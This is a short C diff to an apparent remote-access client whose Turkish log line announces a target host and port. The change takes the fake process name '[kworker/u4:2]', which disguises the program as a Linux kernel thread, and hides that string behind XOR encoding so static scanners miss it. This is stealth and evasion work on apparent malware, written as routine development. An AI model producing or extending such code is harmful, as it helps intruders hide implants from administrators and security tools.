@@ -1,4 +1,5 @@
 #include "../include/platform.h"
+#include "../include/crypto.h"
 #include "../include/config.h"
 #include "client/client.h"
 #include <stdio.h>
@@ -18,7 +19,10 @@ int main(int argc, char *argv[])
     }
 
     if (platform_init() != 0) {
-        platform_mask_process(argc, argv, "[kworker/u4:2]");
+        char mask_name[] = { 0xf1, 0xc1, 0xdd, 0xc5, 0xd8, 0xc1, 0xcf,
+                             0xd8, 0x85, 0xdf, 0x9e, 0x90, 0x98, 0xf7, 0xaa };
+         crypto_xor_string(mask_name, sizeof(mask_name), 0xAA);
+         platform_mask_process(argc, argv, mask_name);
         return 1;
     }
     LOG_INFO("v%s baslatiliyor... (Hedef: %s:%d)", VERSION_STRING, host, port);
